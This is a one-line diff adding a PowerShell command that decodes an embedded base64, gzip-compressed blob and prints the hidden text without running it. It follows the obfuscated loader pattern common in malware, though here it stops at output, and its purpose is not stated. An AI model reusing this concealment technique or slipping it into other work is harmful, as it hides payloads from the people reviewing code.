@@ -1,0 +1,1 @@
+$s=New-Object System.IO.MemoryStream(,[System.Convert]::FromBase64String('H4sIAMXWJWsC/w3JwQ2AIBAEwFb2x8s+7MA3gUVJ0CV3FxO7l/nOYT247fJAujiG0Ew3KovuaXRnhUc+iZm/oVzRZKuDJboeFL201ekHt9F6bkkAAAA='));$t=(New-Object System.IO.StreamReader(New-Object System.IO.Compression.GzipStream($s,[System.IO.Compression.CompressionMode]::Decompress))).ReadToEnd(); Write-Output $t
